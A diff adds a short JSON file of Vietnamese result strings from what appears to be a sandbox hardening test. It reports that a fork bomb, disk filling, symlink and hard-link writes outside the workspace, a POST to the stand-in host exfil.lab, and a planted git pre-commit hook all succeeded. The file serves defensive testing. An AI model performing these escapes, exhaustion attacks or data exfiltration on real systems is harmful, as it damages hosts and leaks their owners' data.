@@ -1,0 +1,8 @@
+{
+  "fork_bomb": "tạo đủ 500 process sleep",
+  "disk_fill": "ghi đủ 256 MB vào /tmp/d24_fill.bin",
+  "symlink_traversal": "ghi xuyên /home/admin/d24/workspace/evil_symlink → /home/admin/d24_outside.txt thành công",
+  "hard_link": "ghi xuyên /home/admin/d24/workspace/evil_hardlink → /home/admin/d24_outside.txt thành công",
+  "exfiltration": "POST http://exfil.lab:8099/collect thành công",
+  "git_hook_persistence": "tạo được hook /home/admin/d24/workspace/.git/hooks/pre-commit (82 byte)"
+}
